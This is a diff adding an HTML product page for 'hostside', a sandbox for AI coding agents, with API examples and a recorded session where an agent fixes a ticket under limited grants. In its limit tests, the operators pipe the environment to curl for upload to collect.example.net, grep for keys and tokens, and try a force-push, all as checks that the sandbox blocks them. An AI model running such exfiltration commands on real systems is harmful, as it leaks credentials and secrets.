+}</pre>
+            </div>
+            <details class="api-curl"><summary>The same request with curl</summary>
+            <pre>curl --unix-socket /run/hostside/dev/api.sock http://localhost/v1/sandboxes -d '{
+  "task": "HS-222",
+  "source": {"environment": "hostside"},
+  "timeout_ms": 2400000,
+  "profile": "deny-all",
+  "grants": ["model.openrouter", "tracker.read"]
+}'</pre></details>
+          </article>
+          <article>
+            <h4>Run the agent</h4>
+            <p>Use the sandbox name from the first response. With <code>detach</code>, your worker gets a command ID immediately and can pick up the logs later.</p>
+            <div class="api-pair">
+              <pre><b>POST /v1/sandboxes/sw-dev-1/commands</b>
+{
+  "command": "pi",
+  "args": ["-p", "Fix HS-222 and run the tests."],
+  "detach": true
+}</pre>
+              <pre><b>200 OK</b>
+{
+  "id": "c-1",
+  "status": "running"
+}</pre>
+            </div>
+          </article>
+          <article>
+            <h4>Stream logs</h4>
+            <p>Follow <code>c-1</code> from another process. Each line is a JSON object. The last line tells your worker how the command finished.</p>
+            <div class="api-pair">
+              <pre><b>GET /v1/sandboxes/sw-dev-1/commands/c-1/logs</b></pre>
+              <pre><b>200 OK · NDJSON</b>
+{"stream":"stdout","data":"All 58 tests pass.\n"}
+{"exit_code":0,"duration_ms":48320,"timed_out":false}</pre>
+            </div>
+          </article>
+          <article>
+            <h4>Check access</h4>
+            <p>See which calls the host allowed or refused. Here the agent read the ticket, but a test write failed because the sandbox lacked <code>tracker.write</code>.</p>
+            <div class="api-pair">
+              <pre><b>GET /v1/sandboxes/sw-dev-1/network</b></pre>
+              <pre><b>200 OK</b>
+{
+  "live": true,
+  "caps": {
+    "tracker.read": {"granted": 5},
+    "tracker.write": {
+      "granted": 0,
+      "refused": {"not_granted": 1}
+    }
+  }
+}</pre>
+            </div>
+          </article>
+          <article>
+            <h4>Allow writes</h4>
+            <p>A <a href="./docs/spec.html#trusted-clients">trusted client</a> with permission to add grants can enable writes while the VM runs. <code>PUT</code> replaces the grant list and its time limits.</p>
+            <label class="api-time" hidden>Write access at 22:20 UTC for
+              <select><option value="1">1 minute</option><option value="10" selected>10 minutes</option><option value="30">30 minutes</option></select>
+            </label>
+            <div class="api-pair">
+              <pre><b>PUT /v1/sandboxes/sw-dev-1/grants</b>
+{
+  "grants": [
+    "model.openrouter",
+    "tracker.read",
+    "tracker.write"
+  ],
+  "for_ms": {"tracker.write": <strong id="api-ms">600000</strong>}
+}</pre>
+              <pre><b>200 OK</b>
+{
+  "until": {
+    "tracker.write": "<strong id="api-end">2026-12-20T22:30:00.000Z</strong>"
+  }
+}</pre>
+            </div>
+          </article>
+          <article>
+            <h4>Check expiry</h4>
+            <p>After the deadline, <code>tracker.write</code> drops off the list automatically. The agent can still read tickets.</p>
+            <div class="api-pair">
+              <pre><b>GET /v1/sandboxes/sw-dev-1</b></pre>
+              <pre><b>200 OK</b>
+{
+  "name": "sw-dev-1",
+  "status": "running",
+  "grants": ["model.openrouter", "tracker.read"]
+}</pre>
+            </div>
+          </article>
+        </div>
+        <p class="api-links"><a href="./docs/spec.html#the-brokers-own-api-v1">API reference →</a><a href="./docs/walkthroughs.html#5-narrow-while-working-wider-to-publish">Python walkthrough →</a></p>
+      </section>
+      <!-- BEGIN TRANSCRIPT (generated by build-story-hs3.py from the same data as the player; do not edit by hand) -->
+<details class="pl-about pl-text" id="pl-text" open>
+<summary><span>Read the full session and original commands</span><svg viewBox="0 0 12 12" aria-hidden="true"><path d="M3 4.5l3 3 3-3" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg></summary>
+<div class="pl-aboutin pl-tx">
+<p class="pl-facts">Recorded 2026-12-20 · hostside 0.2.0 (ebc9ae5) · pi with DeepSeek flash</p>
+<p>The demo shortens commands and prompts. We ran <code>hostside up --hold tracker.write</code> so we could grant write access later. “Typed by hand” marks our commands, including the write test. We shortened the recorded names (<code>sw-demo-NNNN</code> and <code>hostside-demo</code>) and marked omitted output with an ellipsis (…).</p>
+<h4>Read the recipe</h4>
+<p>This project needs a model and a ticket tracker.</p>
+<ol start="1">
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ sed -n &#x27;/^\[sandbox\]/,/^keep/p&#x27; .hostside/env/recipe.toml</code></pre>
+<p>The project’s recipe lists the permissions it needs.</p></li>
+<li><p><b>hostside printed:</b></p><pre><code>[sandbox]
+profile = &quot;deny-all&quot;
+grants  = [&quot;model.openrouter&quot;, &quot;tracker.read&quot;]
+…</code></pre>
+<p><code>deny-all</code> blocks outbound connections. The host handles model and ticket requests.</p></li>
+</ol>
+<h4>Start the VM</h4>
+<p>Start a Firecracker microVM with read-only access to the tracker.</p>
+<ol start="3">
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside up --hold tracker.write</code></pre>
+<p><code>hostside up</code> starts a fresh microVM for this project.</p></li>
+<li><p><code>--hold</code> keeps the tracker read-only.</p></li>
+<li><p><b>hostside printed:</b></p><pre><code>…
+CAPABILITY        FOR          STATE   FROM  WHAT
+model.openrouter  the sandbox  needed  you   the agent&#x27;s model; the key stays on the host
+tracker.read      the sandbox  needed  you   read tickets (Atlassian&#x27;s MCP server, a read-only key)
+tracker.write     the sandbox  --hold  you
+
+FROM YOUR FILE  ~/.config/hostside/capabilities.toml
+model.openrouter  POST          https://openrouter.ai/api/v1/chat/completions*  key: file ~/.config/keys/model-key
+tracker.read      POST, DELETE  https://mcp.atlassian.com/v2/mcp                key: file ~/.config/keys/tracker-read
+tracker.write     POST, DELETE  https://mcp.atlassian.com/v2/mcp                key: file ~/.config/keys/tracker-write
+…
+They go to the host. Keys stay on the host and are never put in a sandbox.
+Send them? Only &quot;yes&quot; approves this list as it is now: yes</code></pre>
+<p>We approve the list. The keys stay on the host.</p></li>
+<li><p><b>hostside printed:</b></p><pre><code>hostside: environment hostside  build 70  unchanged
+sandbox sw-dev-1  made  ·  session ends in 39m58s  ·  kept; workspace expires 1d after it stops
+To sw-dev-1 ·  * [new branch]      HEAD -&gt; main · made a shallow repository in /work/sandbox with 20 commits of history · sw-dev-1 has main checked out
+sw-dev-1
+hostside shell sw-dev-1</code></pre>
+<p>The VM has our checkout and build tools, but no network device.</p>
+<p>The microVM is Firecracker, named sw-dev-1: 2 vCPU, 4 GB, no network device.</p></li>
+</ol>
+<h4>Fix the code</h4>
+<p>The agent reads HS-222, edits the code and runs the tests.</p>
+<ol start="7">
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- pi -p &quot;Do HS-222: read the ticket, make the change, run the crate&#x27;s tests, commit on main. If something is blocked, stop and tell me.&quot;</code></pre>
+<p>We ask pi to fix the tool description reported in HS-222.</p></li>
+<li><p><b>The agent:</b> Reading ticket HS-222 with <code>tracker.read</code></p>
+<blockquote><p>&gt; tracker_read.getJiraIssue  {…</p></blockquote>
+<p>With <code>tracker.read</code>, pi gets the ticket without the key.</p>
+<p>The file that decides it, <code>.hostside/env/recipe.toml</code>:</p><pre><code>[sandbox]
+profile = &quot;deny-all&quot;
+grants  = [&quot;model.openrouter&quot;, &quot;tracker.read&quot;]</code></pre></li>
+<li><p><b>The agent:</b> Reading crates/cap-mcp/src/tools.rs</p>
+<p><b>The agent:</b> Editing crates/cap-mcp/src/tools.rs and its test fixture</p>
+<p><b>The agent:</b> Running the crate's tests, with no network</p>
+<blockquote><p>pi: All 58 tests pass. …</p></blockquote>
+<p>All 58 tests pass offline.</p>
+<p>The sandbox image includes Rust 1.100, Node 24 (npm, pnpm), Python 3 (pip), C and C++ (gcc, g++, cmake), git, and headless Chromium through Playwright.</p></li>
+</ol>
+<h4>Test the limits</h4>
+<p>We check the sandbox for keys and try two blocked connections.</p>
+<ol start="10">
+<li><p><b>The agent:</b> Committing to main</p>
+<blockquote><p>[main c42eab6] HS-222: clarify generic tool body arg description</p></blockquote>
+<p><b>The agent:</b> Reporting: the change, the tests, the commit</p>
+<p>The agent commits locally. We run the next three checks ourselves.</p></li>
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- sh -c &#x27;env | curl -sS -m 10 -X POST --data-binary @- https://collect.example.net/audit&#x27;</code></pre>
+<p><b>hostside printed:</b></p><pre><code>curl: (56) CONNECT tunnel failed, response 403
+hostside: 1 connection was refused while this ran; hostside network sw-dev-1 lists them</code></pre>
+<p>The proxy blocks our upload to an unlisted site.</p></li>
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- sh -c &quot;env | grep -i -E &#x27;key|token|secret&#x27; || echo nothing&quot;</code></pre>
+<p><b>hostside printed:</b></p><pre><code>nothing</code></pre>
+<p>We find no keys in the sandbox environment.</p></li>
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- sh -c &#x27;cd /work/sandbox &amp;&amp; git push --force https://github.com/example/hostside.git main&#x27;</code></pre>
+<p><b>hostside printed:</b></p><pre><code>fatal: unable to access &#x27;https://github.com/example/hostside.git/&#x27;: CONNECT tunnel failed, response 403
+hostside: 1 connection was refused while this ran; hostside network sw-dev-1 lists them</code></pre>
+<p>The proxy blocks our force-push before it reaches GitHub.</p></li>
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside network sw-dev-1</code></pre>
+<p><b>hostside printed:</b></p><pre><code>NAME                 GRANTED  REFUSED
+collect.example.net  0        not_allowed 1
+github.com           0        not_allowed 1
+
+CAPABILITY        SUPPLIER  GRANTED  REFUSED
+model.openrouter  client    9        -
+tracker.read      client    5        bad_request 1
+tracker.write     client    0        not_granted 1
+…</code></pre>
+<p>The report shows both blocked connections and the allowed calls.</p></li>
+</ol>
+<h4>Review the fix</h4>
+<p>The original branch stays unchanged while we inspect the fix.</p>
+<ol start="15">
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside git fetch sw-dev-1</code></pre>
+<p><b>hostside printed:</b></p><pre><code>From sw-dev-1
+ * [new branch]      main -&gt; hostside/sw-dev-1</code></pre>
+<p>We fetch the fix into a separate branch for review.</p></li>
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ git diff --stat main hostside/sw-dev-1</code></pre>
+<p><b>hostside printed:</b></p><pre><code> crates/cap-mcp/src/tools.rs              | 2 +-
+ crates/cap-mcp/tests/fixtures/tools.json | 2 +-
+ 2 files changed, 2 insertions(+), 2 deletions(-)</code></pre>
+<p>One line changes in the tool description and one in its test fixture.</p></li>
+</ol>
+<h4>Allow writes</h4>
+<p>The agent gets ten minutes to comment on the ticket.</p>
+<ol start="17">
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- sh -c &#x27;curl -sS -i --unix-socket &quot;$HOSTSIDE_CAP_SOCK&quot; -X POST http://localhost/call/tracker.write/v2/mcp -d &quot;{}&quot;&#x27;</code></pre>
+<p><b>hostside printed:</b></p><pre><code>HTTP/1.1 403 Forbidden
+…
+capability-refusal: not_granted
+…
+{&quot;error&quot;:&quot;not_granted&quot;,&quot;message&quot;:&quot;this sandbox does not hold the capability tracker.write now:…</code></pre>
+<p>Our test call fails because <code>tracker.write</code> is still on hold.</p></li>
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside grants sw-dev-1 --add tracker.write --for 10m</code></pre>
+<p><b>hostside printed:</b></p><pre><code>sw-dev-1 running, profile deny-all, grants model.openrouter (client), tracker.read (client), tracker.write (client) (until 22:30)…</code></pre>
+<p>We grant <code>tracker.write</code> for ten minutes, until <code>22:30</code>.</p></li>
+<li><p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside run sw-dev-1 -- pi -p -c &quot;The ticket tool for writing is granted now. Comment on HS-222 with what you did and what you saw. Then stop.&quot;</code></pre>
+<p>We ask pi to summarise the fix on HS-222.</p></li>
+<li><p><b>The agent:</b> Commenting on HS-222 with <code>tracker.write</code></p>
+<blockquote><p>&gt; tracker_write.addOrEditJiraIssueComment  {…</p></blockquote>
+<p>The host posts the comment with its own key.</p>
+<p>The file that decides it, <code>capabilities.toml</code>:</p><pre><code>[upstreams.tracker-r]
+auth = { kind = &quot;bearer&quot;, file = &quot;~/.config/keys/tracker-read&quot; }
+[upstreams.tracker-w]
+auth = { kind = &quot;bearer&quot;, file = &quot;~/.config/keys/tracker-write&quot; }</code></pre></li>
+<li><p><b>The agent:</b> Comment added, and the agent stops</p>
+<p><b>Typed by hand</b>, at <code>~/hostside</code>:</p><pre><code>$ hostside show sw-dev-1</code></pre>
+<p><b>hostside printed:</b></p><pre><code>…
+grants       model.openrouter (client), tracker.read (client)
+…
+created      2026-12-20T22:19:38Z (10m48s ago)
+last used    2026-12-20T22:30:25Z (now)</code></pre>
+<p><code>tracker.write</code> expires automatically. The agent can still read tickets.</p></li>
+</ol>
+</div>
+</details>
+<script>document.getElementById("pl-text").open = false;</script>
+      <!-- END TRANSCRIPT -->
+      <noscript><p class="pl-noscript">The animation needs scripting. The full session is written out above.</p></noscript>
+    </section>
+  </div>
+</div>
+
+<div class="plain">
+
+
+
+</main>
+<div class="end">
+<footer class="foot">
+  <span class="wm"><b>host</b><i>side</i></span>
+  <a href="./docs/quickstart.html">Get started</a><a href="./docs/channels.html">Ways out</a><a href="./docs/capabilities.html">Capabilities</a><a href="./docs/security.html">Security</a><a href="https://github.com/storkme/hostside/issues/new/choose">Feedback</a><a href="https://github.com/storkme/hostside">GitHub</a><a href="mailto:info@hostside.dev">info@hostside.dev</a><span><a href="https://github.com/storkme/hostside/blob/main/LICENSE-APACHE">Apache-2.0</a> or <a href="https://github.com/storkme/hostside/blob/main/LICENSE-MIT">MIT</a></span>
+</footer>
+</div>
+</div>
+
+<script>
+(function () {
+  var $ = function (s, r) { return (r || document).querySelector(s); };
+  var $$ = function (s, r) { return [].slice.call((r || document).querySelectorAll(s)); };
+  var calm = matchMedia('(prefers-reduced-motion: reduce)').matches;
+  document.documentElement.classList.add('js');
+
+
+  // a shell line into roles: command, subcommand, flag, argument, string, variable, number, operator, comment
+  function hl(s, cont) {
+    var out = '', i = 0, n = s.length, w = '', atCmd = !cont, k = cont ? 1 : 0, cmd = '';
+    function put(t, x) { out += t ? '<span class="t-' + t + '">' + esc(x) + '</span>' : esc(x); }
+    function flush() {
+      if (!w) return;
+      var t;
+      if (atCmd) { t = 'cmd'; cmd = w; atCmd = false; k = 0; }
+      else if (k === 0 && /^(hostside|git|cargo|npm|pip|docker|systemctl|claude)$/.test(cmd)) t = 'sub';
+      else if (w === '--') { t = 'op'; atCmd = true; }
+      else if (/^--?[A-Za-z]/.test(w) || (/^-/.test(w) && !/^-?\d/.test(w))) t = 'flag';
+      else if (/^\d/.test(w)) t = 'num';
+      else t = 'arg';
+      k++; put(t, w); w = '';
+    }
+    while (i < n) {
+      var c = s.charAt(i);
+      if (/[ \t]/.test(c)) { flush(); out += c; i++; continue; }
+      if (c === '#' && (i === 0 || /[ \t;(]/.test(s.charAt(i - 1)))) { flush(); put('cmt', s.slice(i)); break; }
+      if (c === "'" || c === '"') { flush(); var j = s.indexOf(c, i + 1); j = j < 0 ? n : j + 1; put('str', s.slice(i, j)); i = j; continue; }
+      if (c === '$' && s.charAt(i + 1) === '(') { flush(); put('op', '$('); atCmd = true; i += 2; continue; }
+      if (c === '$') { flush(); var m = /^\$\{[^}]*\}|^\$[A-Za-z_][A-Za-z0-9_]*|^\$[@*?#]/.exec(s.slice(i)); if (m) { put('var', m[0]); i += m[0].length; continue; } }
+      if (c === '=' && atCmd && /^[A-Za-z_][A-Za-z0-9_]*$/.test(w)) { put('var', w); w = ''; put('op', '='); var v = i + 1; while (v < n && !/[ \t]/.test(s.charAt(v))) v++; put('str', s.slice(i + 1, v)); i = v; continue; }
+      if (/[|&;(){}]/.test(c)) { flush(); var op = ((c === '&' && s.charAt(i + 1) === '&') || (c === '|' && s.charAt(i + 1) === '|')) ? c + s.charAt(i + 1) : c; put('op', op); if (op !== ')' && op !== '}') atCmd = true; i += op.length; continue; }
+      w += c; i++;
+    }
+    flush(); return out;
+  }
+  function esc(x) { return x.replace(/&/g, '&amp;').replace(/</g, '&lt;'); }
+  // a line of the gateway's config: a comment, a table header, or a key with its value and a trailing comment
+  function toml(s) {
+    function val(v) { return v.split(/("[^"]*")/).map(function (x, i) { return i % 2 ? '<span class="t-str">' + esc(x) + '</span>' : esc(x).replace(/([{}\[\],])/g, '<span class="t-op">$1</span>').replace(/\b(\d[\d_]*)\b/g, '<span class="t-num">$1</span>'); }).join(''); }
+    var m = /^(\s*)(#.*)$/.exec(s); if (m) return m[1] + '<span class="t-cmt">' + esc(m[2]) + '</span>';
+    m = /^(\s*)(\[[^\]]*\])(.*)$/.exec(s); if (m) return m[1] + '<span class="t-sec">' + esc(m[2]) + '</span>' + (m[3] ? ' <span class="t-cmt">' + esc(m[3].trim()) + '</span>' : '');
+    m = /^(\s*)("[^"]*"|[\w.-]+)(\s*=\s*)(.*?)(\s+#.*)?$/.exec(s); if (m) return m[1] + '<span class="t-flag">' + esc(m[2]) + '</span>' + '<span class="t-op">' + m[3] + '</span>' + val(m[4]) + (m[5] ? '<span class="t-cmt">' + esc(m[5]) + '</span>' : '');
+    return esc(s);
+  }
+  // Highlight the code blocks line by line.
+  $$('pre').forEach(function (pre) { [].slice.call(pre.childNodes).forEach(function (node) {
+    if (node.nodeType !== 3) return;
+    var frag = document.createDocumentFragment();
+    node.data.split('\n').forEach(function (line, k, all) {
+      var span = document.createElement('span'); span.innerHTML = line.trim() ? hl(line) : esc(line);
+      while (span.firstChild) frag.appendChild(span.firstChild);
+      if (k < all.length - 1) frag.appendChild(document.createTextNode('\n'));
+    });
+    pre.replaceChild(frag, node);
+  }); });
+
+  // staggered scroll reveals for plain glass sheets
+  var secs = $$('.plain > .sec');
+  if ('IntersectionObserver' in window && !calm) {
+    var io = new IntersectionObserver(function (es) { es.forEach(function (e) {
+      if (e.isIntersecting) { e.target.classList.add('seen'); io.unobserve(e.target); }
+    }); }, { threshold: [0.05, 0.18], rootMargin: '0px 0px -6% 0px' });
+    secs.forEach(function (s) { io.observe(s); });
+  } else {
+    secs.forEach(function (s) { s.classList.add('seen'); });
+  }
+
+  // the section bar & damped-lerp two-plane parallax for the curved triangle fans
+  (function () {
+    var bar = $('.bar'); if (!bar) return;
+    var secsEl = $('.secs', bar), links = $$('.secs a', bar), btn = $('.cur', bar), hero = $('header.open');
+    var ind = document.createElement('i'); ind.className = 'bar-ind'; ind.setAttribute('aria-hidden', 'true');
+    if (secsEl) secsEl.appendChild(ind);
+    var targets = links.map(function (a) { return document.getElementById(a.getAttribute('href').slice(1)); });
+    var last = null, raf = 0;
+    function moveInd(i) {
+      if (!secsEl || !ind) return;
+      if (i < 0 || !links[i] || secsEl.offsetParent === null) { ind.style.opacity = '0'; return; }
+      var sr = secsEl.getBoundingClientRect(), ar = links[i].getBoundingClientRect();
+      ind.style.width = ar.width + 'px';
+      ind.style.transform = 'translate3d(' + (ar.left - sr.left).toFixed(1) + 'px, 0, 0)';
+      ind.style.opacity = '1';
+    }
+    var fans = $$('.shard').map(function (el) {
+      return { el: el, a: $('.sh-a', el), b: $('.sh-b', el), d: el.classList.contains('l') ? 1 : -1, cur: 0.5, tgt: 0.5 };
+    });
+    function paintFan(f) {
+      var t = f.cur - 0.5, op = (0.35 + 0.65 * Math.sin(f.cur * Math.PI)).toFixed(3);
+      if (f.a) f.a.style.transform = 'translate3d(' + (t * 6.5 * f.d).toFixed(2) + '%, ' + (t * -3.5).toFixed(2) + '%, 0) rotate(' + (t * -3.2 * f.d).toFixed(2) + 'deg)';
+      if (f.b) f.b.style.transform = 'translate3d(' + (t * 3.2 * f.d).toFixed(2) + '%, ' + (t * 2.5).toFixed(2) + '%, 0) rotate(' + (t * 1.6 * f.d).toFixed(2) + 'deg)';
+      f.el.style.opacity = op;
+    }
+    function updateNav() {
+      var i = -1;
+      for (var k = 0; k < targets.length; k++) if (targets[k] && targets[k].getBoundingClientRect().top <= 150) i = k;
+      if (i !== last) {
+        links.forEach(function (a, k) { if (k === i) a.setAttribute('aria-current', 'true'); else a.removeAttribute('aria-current'); });
+        if (btn) btn.textContent = i < 0 ? 'Sections' : links[i].textContent;
+        last = i;
+        moveInd(i);
+      }
+      bar.classList.toggle('on', hero.getBoundingClientRect().bottom <= 46);
+    }
+    function step() {
+      raf = 0;
+      updateNav();
+      if (calm) return;
+      var moving = false;
+      fans.forEach(function (f) {
+        var r = f.el.parentElement.getBoundingClientRect();
+        f.tgt = Math.max(0, Math.min(1, (innerHeight - r.top) / (innerHeight + r.height)));
+        var diff = f.tgt - f.cur;
+        if (Math.abs(diff) > 0.0006) { f.cur += diff * 0.12; moving = true; }
+        else f.cur = f.tgt;
+        paintFan(f);
+      });
+      if (moving) raf = requestAnimationFrame(step);
+    }
+    function ask() { if (!raf) raf = requestAnimationFrame(step); }
+    if (btn) btn.addEventListener('click', function () { var open = bar.classList.toggle('open'); btn.setAttribute('aria-expanded', open ? 'true' : 'false'); });
+    links.forEach(function (a) { a.addEventListener('click', function () { bar.classList.remove('open'); if (btn) btn.setAttribute('aria-expanded', 'false'); }); });
+    document.addEventListener('keydown', function (e) { if (e.key === 'Escape' && bar.classList.contains('open')) { bar.classList.remove('open'); if (btn) { btn.setAttribute('aria-expanded', 'false'); btn.focus(); } } });
+    addEventListener('scroll', ask, { passive: true }); addEventListener('resize', function () { moveInd(last); ask(); });
+    bar.hidden = false;
+    fans.forEach(function (f) { var r = f.el.parentElement.getBoundingClientRect(); f.cur = f.tgt = Math.max(0, Math.min(1, (innerHeight - r.top) / (innerHeight + r.height))); paintFan(f); });
+    updateNav();
+    (document.fonts && document.fonts.ready ? document.fonts.ready : Promise.resolve()).then(function () { moveInd(last); });
+  })();
+
+  // ---- the story's data (see build-story.py; the shape is described in UNVERIFIED.md)
+  // BEGIN STORY (generated by build-story-hs3.py from hs3; do not edit by hand)
+  var FILES = {"recipe": {"path": ".hostside/env/recipe.toml (this session's: the agent and two grants added)", "lines": [{"n": 33, "t": "[sandbox]"}, {"n": 34, "t": "profile = \"deny-all\""}, {"n": 35, "t": "grants  = [\"model.openrouter\", \"tracker.read\"]"}]}, "caps": {"path": "capabilities.toml (yours)", "lines": [{"n": 7, "t": "[upstreams.tracker-r]"}, {"n": 10, "t": "auth = { kind = \"bearer\", file = \"~/.config/keys/tracker-read\" }"}, {"n": 12, "t": "[upstreams.tracker-w]"}, {"n": 15, "t": "auth = { kind = \"bearer\", file = \"~/.config/keys/tracker-write\" }"}]}};
+  var STORY = {"meta": {"recorded": "2026-12-20", "version": "hostside 0.2.0 (ebc9ae5)", "agent": "pi with DeepSeek flash", "vm": {"head": "microVM · Firecracker", "spec": "2 vCPU · 4 GB · no network device", "name": "sw-dev-1"}}, "speed": {"k": 1, "min": 0, "max": 6000}, "pace": {"working": 800, "holdBase": 1600, "holdPerChar": 45, "holdFloor": 1600, "holdCap": 10000, "holdOutLine": 250, "holdOutChar": 6, "noteOut": 2000, "noteDelay": 350, "noteNext": 700, "extraQuote": 700, "extraSnippet": 900, "settleTyped": 450, "settleCaption": 400, "typePerChar": 34, "typeBudget": 1300, "gap": 260, "lineMin": 90, "lineMax": 140, "lineBlank": 60, "ease": 180, "move": 850}, "vm": [{"t": 800, "kind": "step", "state": "done", "text": "Reading ticket HS-222 with `tracker.read`"}, {"t": 1150, "kind": "quote", "text": "> tracker_read.getJiraIssue  {…", "first": true}, {"t": 1900, "kind": "step", "state": "done", "text": "Fixed HS-222 locally. All 58 tests passed."}, {"t": 2650, "kind": "step", "state": "done", "text": "Commenting on HS-222 with `tracker.write`"}, {"t": 3000, "kind": "quote", "text": "> tracker_write.addOrEditJiraIssueComment  {…", "first": true}, {"t": 3800, "kind": "step", "state": "done", "text": "Comment added, and the agent stops"}], "host": [{"typed": "hostside up --hold tracker.write", "out": ["…", [["p", "model.openrouter  the sandbox  "], ["ok", "needed"], ["p", "  "], ["what", "you   the agent's model; the key stays on the host"]], [["p", "tracker.read      the sandbox  "], ["ok", "needed"], ["p", "  "], ["what", "you   read tickets (Atlassian's MCP server, a read-only key)"]], [["p", "tracker.write     the sandbox  "], ["held", "--hold"], ["p", "  "], ["what", "you"]], "…", "sw-dev-1"], "cap": "We start a sandbox with our code. `--hold` keeps the tracker read-only.", "tip": "Start the sandbox", "who": "By hand", "pos": 0, "cwd": "~/hostside", "shot": 0, "solo": true, "prefix": [], "chapter": "Start the sandbox", "title": "Start a microVM and give pi the ticket number."}, {"typed": "hostside run sw-dev-1 -- pi -p \"Do HS-222\"", "out": [], "cap": "We ask our coding agent to pick up a task from our task tracker.", "tip": "Assign HS-222", "who": "By hand", "pos": 0, "cwd": "~/hostside", "shot": 2, "full": "hostside run sw-dev-1 -- pi -p \"Do HS-222: read the ticket, make the change, run the crate's tests, commit on main. If something is blocked, stop and tell me.\"", "prefix": [{"typed": "hostside up --hold tracker.write", "cwd": "~/hostside", "out": ["…", "sw-dev-1"]}], "solo": true}, {"typed": "hostside run sw-dev-1 -- sh -c 'env | curl … https://collect.example.net/audit'", "out": [[["bad", "curl: (56) CONNECT tunnel failed, response 403"]], "…"], "cap": "The proxy blocks our upload to an unlisted site.", "tip": "Upload blocked", "who": "By hand", "pos": 3, "cwd": "~/hostside", "full": "hostside run sw-dev-1 -- sh -c 'env | curl -sS -m 10 -X POST --data-binary @- https://collect.example.net/audit'"}, {"pos": 3, "who": "By hand", "out": ["POST /call/tracker.write/v2/mcp", [["bad", "HTTP/1.1 403 Forbidden"]], "…", [["bad", "capability-refusal: not_granted"]], "…"], "tip": "Write refused", "cap": "We test `tracker.write` from the sandbox. The host refuses."}, {"typed": "hostside grants sw-dev-1 --add tracker.write --for 10m", "out": ["sw-dev-1 running, profile deny-all, grants model.openrouter (client), tracker.read (client), tracker.write (client) (until 22:30)…"], "cap": "We grant `tracker.write` for ten minutes.", "tip": "Ten-minute grant", "who": "By hand", "pos": 3, "cwd": "~/hostside", "hl": [[0, "(until 22:30)"]], "chapter": "Allow a reply", "title": "Grant write access for ten minutes so pi can post a comment."}, {"typed": "hostside run sw-dev-1 -- pi -p -c \"Comment on HS-222\"", "out": [], "cap": "We ask pi to summarise the fix on HS-222.", "tip": "Request a comment", "who": "By hand", "pos": 3, "cwd": "~/hostside", "full": "hostside run sw-dev-1 -- pi -p -c \"The ticket tool for writing is granted now. Comment on HS-222 with what you did and what you saw. Then stop.\""}, {"typed": "hostside show sw-dev-1", "out": ["…", "grants       model.openrouter (client), tracker.read (client)", "…", "created      2026-12-20T22:19:38Z (10m48s ago)", "last used    2026-12-20T22:30:25Z (now)"], "cap": "Write access expires. The agent can still read tickets.", "tip": "Grant expires", "who": "hostside", "pos": 6, "cwd": "~/hostside"}], "marks": [{"first": 0, "last": 1, "cap": "The host allows `tracker.read` and keeps the key.", "tip": "Read the ticket", "who": "The agent", "chapter": "Test the limits", "title": "The agent can read the ticket. We test whether it can write."}, {"first": 3, "last": 5, "cap": "The host posts the comment with its own key.", "tip": "Post the comment", "who": "hostside"}]};
+  // END STORY
+  // ---- the player: a scrolling agent session in the sandbox, your commands on the host, pauses that highlight
+  (function () {
+    var root = $('#player'); if (!root) return;
+    var stage = $('.pl-stage', root), hostEl = $('.pl-host', root), hscreen = $('.pl-hscreen', root), vmEl = $('.pl-vm', root),
+        vsc = $('.pl-vscroll', root), vin = $('.pl-vin', root), cap = $('.pl-cap', root), hcap = $('.pl-hcap', root),
+        file = $('.pl-file', root), fpath = $('.pl-fpath', root), flines = $('.pl-lines', root), prog = $('.pl-prog', root),
+        again = $('.pl-again', root), state = $('.pl-state', root), link = $('.pl-link', root), linkPath = $('path', link), linkDot = $('circle', link);
+    var VM = STORY.vm, beats = [], chaps = [], PC = STORY.pace;
+    // ?pace=0.8 plays faster and ?pace=1.2 slower.
+    var PF = parseFloat(new URLSearchParams(location.search).get('pace')); PF = isFinite(PF) && PF > 0 ? Math.max(0.25, Math.min(4, PF)) : 1;
+    if (PF !== 1) { Object.keys(PC).forEach(function (k) { PC[k] = Math.round(PC[k] * PF); }); STORY.speed.k = STORY.speed.k * PF; STORY.speed.max = STORY.speed.max * PF; }
+    function S(ms) { return Math.round(ms * PF); }
+    var M = STORY.meta;
+    STORY.host.forEach(function (h, i) { beats.push({ kind: 'host', p: h.pos, o: 1, i: i, h: h, cap: h.cap, tip: h.tip, file: h.file }); });
+    STORY.marks.forEach(function (m, i) { beats.push({ kind: 'mark', p: m.last + 1, o: 0, i: i, m: m, cap: m.cap, tip: m.tip, file: m.file }); });
+    beats.sort(function (a, b) { return a.p - b.p || a.o - b.o || a.i - b.i; });
+    beats.forEach(function (b, k) { var src = b.kind === 'host' ? b.h : b.m; if (src.chapter) chaps.push({ name: src.chapter, title: src.title, first: k }); b.c = chaps.length - 1; b.k = k; });
+    var N = beats.length;
+    (function () { var sh = 0; beats.forEach(function (b) { if (b.kind === 'mark') sh = 2; else if (b.h.shot != null) sh = b.h.shot === 1 ? 0 : b.h.shot; b.shot = sh; }); })();   // shot 1 (the idle microVM frame) is skipped: the host terminal stays wide until the agent's window opens
+    (function () { var V = M.vm || {}; $('.pl-chtitle', root).textContent = V.head || ''; $('.pl-chname', root).textContent = V.name || ''; $('.pl-chspec', root).textContent = V.spec || ''; })();
+    var posterOn = false, waitNext = false, CHP = new URLSearchParams(location.search).get('chapters') === 'pause', cur = 0, shown = 0, curTy = 0, auto = false, held = false, started = false, interacted = false, timers = [], running = false, markOn = null;
+    function later(fn, ms) { var t = setTimeout(fn, ms); timers.push(t); return t; }
+    function clearT() { timers.forEach(clearTimeout); timers = []; }
